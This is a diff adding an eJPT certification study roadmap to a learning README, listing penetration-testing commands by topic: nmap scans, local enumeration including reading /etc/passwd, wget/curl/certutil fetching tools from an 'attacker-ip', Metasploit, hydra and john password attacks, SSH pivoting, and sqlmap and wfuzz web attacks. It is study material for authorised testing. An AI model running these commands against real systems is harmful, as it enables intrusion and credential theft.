@@ -46,3 +46,137 @@ This is for my learning path.
 - **Kali Linux Tools Documentation**: https://www.kali.org/tools/
 - **Nmap Reference Guide**: https://nmap.org/book/man.html
 - **Metasploit Unleashed**: https://www.offsec.com/metasploit-unleashed/
+
+## Organized eJPT Course Roadmap (Goal: Expert Penetration Tester & Ethical Hacker)
+
+> Always practice legally: only test systems you own or have written permission to assess.
+
+### 1) Assessment Methodologies (25%) — Start Here: Information Gathering
+
+#### 1.1 Information Gathering (Passive/Active Recon)
+- **Definition**: Collecting target intelligence before exploitation.
+- **Passive Recon**: No direct interaction with target systems.
+  - Commands:
+    - `whois example.com`
+    - `nslookup example.com`
+    - `dig example.com any +short`
+- **Active Recon**: Direct interaction with target infrastructure.
+  - Commands:
+    - `ping -c 4 target-ip`
+    - `traceroute target-ip`
+    - `whatweb http://target`
+
+#### 1.2 Footprinting & Scanning
+- **Definition**: Discovering hosts, open ports, services, and operating systems.
+- Commands:
+  - `nmap -sn 192.168.1.0/24` (host discovery)
+  - `nmap -sS -Pn -p- target-ip` (full TCP SYN scan)
+  - `nmap -sV -sC target-ip` (service/version + default scripts)
+  - `nmap -O target-ip` (OS detection)
+
+#### 1.3 Vulnerability Assessment
+- **Definition**: Identifying weak configurations and known vulnerabilities.
+- Commands:
+  - `nmap --script vuln target-ip`
+  - `nikto -h http://target`
+  - `searchsploit <service/version>`
+
+---
+
+### 2) Host & Network Auditing (25%)
+
+#### 2.1 System Enumeration
+- **Definition**: Extracting useful system/network details from Linux and Windows.
+- Linux commands:
+  - `id`
+  - `uname -a`
+  - `ip a`
+  - `ss -tulnp`
+- Windows commands:
+  - `whoami`
+  - `systeminfo`
+  - `ipconfig /all`
+  - `netstat -ano`
+
+#### 2.2 Local Enumeration
+- **Definition**: Finding users, permissions, credentials, shares, and sensitive files.
+- Commands:
+  - `cat /etc/passwd`
+  - `sudo -l`
+  - `find / -perm -4000 2>/dev/null`
+  - `net user`
+  - `net localgroup administrators`
+
+#### 2.3 File Transfers
+- **Definition**: Moving tools/payloads between attacker and target.
+- Commands:
+  - `python3 -m http.server 8000` (attacker host)
+  - `wget http://attacker-ip:8000/tool` (Linux target)
+  - `curl -O http://attacker-ip:8000/tool`
+  - `certutil -urlcache -split -f http://attacker-ip/tool.exe tool.exe` (Windows)
+
+---
+
+### 3) Host & Network Penetration Testing (35%)
+
+#### 3.1 Exploitation & Metasploit
+- **Definition**: Gaining access by leveraging known vulnerabilities.
+- Commands:
+  - `msfconsole`
+  - `search <service>`
+  - `use exploit/...`
+  - `set RHOSTS target-ip`
+  - `set LHOST attacker-ip`
+  - `run`
+
+#### 3.2 Password Attacks
+- **Definition**: Testing password strength and credential exposure.
+- Commands:
+  - `hydra -l user -P /usr/share/wordlists/rockyou.txt ssh://target-ip`
+  - `hydra -L users.txt -P pass.txt ftp://target-ip`
+  - `john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt`
+
+#### 3.3 Pivoting & Port Forwarding
+- **Definition**: Reaching internal systems through a compromised host.
+- Commands:
+  - `ip route`
+  - `ssh -L 8080:internal-ip:80 user@pivot-host`
+  - `ssh -D 1080 user@pivot-host`
+  - `proxychains nmap -sT internal-ip`
+  - Metasploit: `run autoroute -s <internal-subnet>`
+
+---
+
+### 4) Web Application Penetration Testing (15%)
+
+#### 4.1 Web Recon & Fuzzing
+- **Definition**: Mapping hidden endpoints and attack surface.
+- Commands:
+  - `gobuster dir -u http://target -w /usr/share/wordlists/dirb/common.txt`
+  - `feroxbuster -u http://target -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt`
+  - `ffuf -u http://target/FUZZ -w /usr/share/wordlists/dirb/common.txt`
+
+#### 4.2 Web Vulnerabilities
+- **Definition**: Discovering flaws like SQLi, auth bypass, and misconfigurations.
+- Commands:
+  - `sqlmap -u "http://target/item.php?id=1" --dbs`
+  - `wfuzz -c -z file,/usr/share/wordlists/rockyou.txt -d "user=admin&pass=FUZZ" http://target/login`
+  - Burp Suite (Proxy + Repeater) for manual validation
+
+---
+
+### Extra Topics to Accelerate Expert-Level Growth
+- **Reporting**: Write clear findings with risk, impact, evidence, and remediation.
+- **Privilege Escalation**: Study Linux/Windows privesc checklists (LinPEAS/WinPEAS usage).
+- **Active Directory Basics**: Users, groups, Kerberos, SMB, common AD attack paths.
+- **Scripting**: Bash/Python automation for recon and result parsing.
+- **OPSEC**: Reduce noisy scans, avoid detection, and preserve evidence.
+- **Blue Team Awareness**: Learn logs/alerts defenders use to detect your techniques.
+
+### Suggested Weekly Structure
+- **Day 1-2**: Information gathering + scanning labs
+- **Day 3**: Enumeration + local auditing labs
+- **Day 4**: Exploitation + password attacks
+- **Day 5**: Web fuzzing + web exploitation
+- **Day 6**: Reporting practice + remediation notes
+- **Day 7**: Review weak areas and repeat labs
